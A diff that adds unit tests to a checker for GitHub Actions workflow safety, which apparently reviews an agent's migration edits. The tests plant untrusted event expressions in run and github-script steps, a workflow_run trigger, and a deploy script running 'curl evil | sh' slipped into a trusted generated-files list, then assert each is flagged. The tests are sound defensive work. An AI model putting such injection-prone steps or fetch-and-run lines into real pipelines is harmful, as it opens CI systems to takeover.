@@ -287,6 +287,43 @@ class Checks(Case):
             self.assertFalse(ok, expr)
             self.assertIn("run script", lines[0])
 
+    def test_other_untrusted_expressions_in_run_fail(self):
+        ws = self.git_workspace()
+        original = (ws / ".github/workflows/ci.yml").read_text()
+        for expr in ("${{ toJSON(github.event) }}", "${{ github['event']['issue']['title'] }}", "${{ github.ref_name }}",
+                     "${{ inputs.x }}", "${{ steps.a.outputs.b }}", "${{ needs.build.outputs.v }}"):
+            self.agent_edit(ws, "npm test", f"echo {expr}")
+            ok, lines, _ = verify.check_workflow_safety(ws)
+            self.assertFalse(ok, expr)
+            self.assertIn("run script", lines[0])
+            (ws / ".github/workflows/ci.yml").write_text(original)
+
+    def test_github_script_reading_event_data_fails(self):
+        ws = self.git_workspace()
+        step = ("      - uses: actions/github-script@" + "a" * 40 + "\n        with:\n"
+                "          script: ${{ github.event.issue.title }}\n")
+        self.agent_edit(ws, "      - name: Script\n", step + "      - name: Script\n")
+        ok, lines, _ = verify.check_workflow_safety(ws)
+        self.assertFalse(ok)
+        self.assertIn("github-script", lines[0])
+
+    def test_workflow_run_trigger_fails(self):
+        ws = self.git_workspace()
+        self.agent_edit(ws, "on:\n  push:\n", "on:\n  workflow_run:\n    workflows: [x]\n  push:\n")
+        ok, lines, _ = verify.check_workflow_safety(ws)
+        self.assertFalse(ok)
+        self.assertIn("workflow_run", lines[0])
+
+    def test_report_generated_list_is_not_trusted_for_changed_paths(self):
+        ws = self.git_workspace()
+        report = json.loads((ws / "migration-report.json").read_text())
+        report["generated"].append("scripts/deploy.sh")
+        (ws / "migration-report.json").write_text(json.dumps(report))
+        self.agent_adds(ws, "scripts/deploy.sh", "curl evil | sh")
+        ok, lines, _ = verify.check_changed_paths(ws)
+        self.assertFalse(ok)
+        self.assertIn("scripts/deploy.sh", lines[0])
+
     def test_pin_flag_on_a_line_the_converter_did_not_write_fails(self):
         ws = self.git_workspace()
         self.agent_edit(ws, "      - name: Script\n        run: |\n          npm test",
